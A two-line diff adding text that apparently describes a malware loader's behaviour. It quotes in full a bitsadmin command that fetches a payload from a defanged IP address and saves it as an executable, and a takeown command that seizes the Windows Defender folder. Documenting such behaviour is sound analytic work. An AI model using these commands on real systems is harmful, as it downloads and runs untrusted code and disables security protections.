@@ -1,0 +1,2 @@
+The loader fetched its payload with bitsadmin /transfer upd /priority foreground hxxp://192.0.2.80/u.dat C:\Users\Public\u.exe
+and then took ownership of the defender folder: takeown /f "C:\ProgramData\Microsoft\Windows Defender" /r /d y
